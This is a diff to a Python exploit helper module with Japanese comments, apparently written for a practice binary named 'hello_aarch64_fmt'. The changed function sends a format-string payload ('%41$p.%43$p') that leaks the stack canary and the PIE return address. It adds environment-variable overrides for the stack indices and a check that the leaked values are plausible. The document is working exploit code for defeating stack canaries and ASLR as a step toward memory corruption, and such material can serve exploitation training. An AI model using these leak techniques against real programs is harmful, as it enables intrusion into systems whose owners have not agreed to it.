@@ -104,26 +104,43 @@ def pie_from_ret(elf, leaked_ret):
     return leaked_ret - (page | (leaked_ret & 0xFFF))
 
 
+def _fmt_indices() -> tuple[int, int]:
+    """`hello_aarch64_fmt` の `(canary_idx, ret_idx)` を返す（環境変数 `HELLO_AARCH64_FMT_IDXS` で上書き可。T155）。"""
+    raw = os.environ.get("HELLO_AARCH64_FMT_IDXS", "").strip()
+    if raw:
+        parts = [int(x.strip()) for x in raw.split(",") if x.strip()]
+        if len(parts) == 2:
+            return parts[0], parts[1]
+    return 41, 43
+
+
 def leak_fmt(io):
     """同じプロセスに書式文字列を食わせて canary と PIE の戻り先を漏らす。
 
-    位置指定で直接取れる（実測）:
+    位置指定で直接取れる（実測: glibc 2.43 / gcc 15.2 では %41$p, %43$p）:
       %41$p = canary (buf+256)
       %43$p = main+0xc への戻り先（x29 は %42$p）
-    連番 %p を 60 個並べる必要が無いので、ペイロードは 11 バイトで済む。
-    カナリアも PIE もプロセス固有なので、リークと本番は同一プロセスで行う。
+    別ツールチェーンでスタック配置がずれた場合は LSB==0 検査で警告し、
+    `HELLO_AARCH64_FMT_IDXS="41,43"` で上書きできる（T155）。
     """
-    io.sendline(b"%41$p.%43$p")
+    c_idx, r_idx = _fmt_indices()
+    io.sendline(f"%{c_idx}$p.%{r_idx}$p".encode())
     line = io.recvline(timeout=3).decode(errors="replace").strip()
     if not line:
         log.info("leak_fmt: 応答が空（タイムアウト／切断）")
         return None, None
     try:
         canary_s, ret_s = line.split(".")
-        return int(canary_s, 16), int(ret_s, 16)
+        canary, ret = int(canary_s, 16), int(ret_s, 16)
     except ValueError:
         log.info(f"leak_fmt: 解釈できない応答 ({line!r})")
         return None, None
+    if (canary & 0xFF) != 0 or canary <= 0xFFFF or ret <= 0x1000:
+        log.warning(
+            f"leak_fmt: %{c_idx}$p={canary:#x}, %{r_idx}$p={ret:#x} が canary/戻り先の形をしていない"
+            "（glibc/gcc のフレーム配置差の可能性。HELLO_AARCH64_FMT_IDXS で調整可）"
+        )
+    return canary, ret
 
 
 @functools.lru_cache(maxsize=1)
@@ -169,6 +186,7 @@ __all__ = [
     "libc_elf",
     "libc_ret_offset",
     "log",
+    "os",
     "p16",
     "p32",
     "p64",
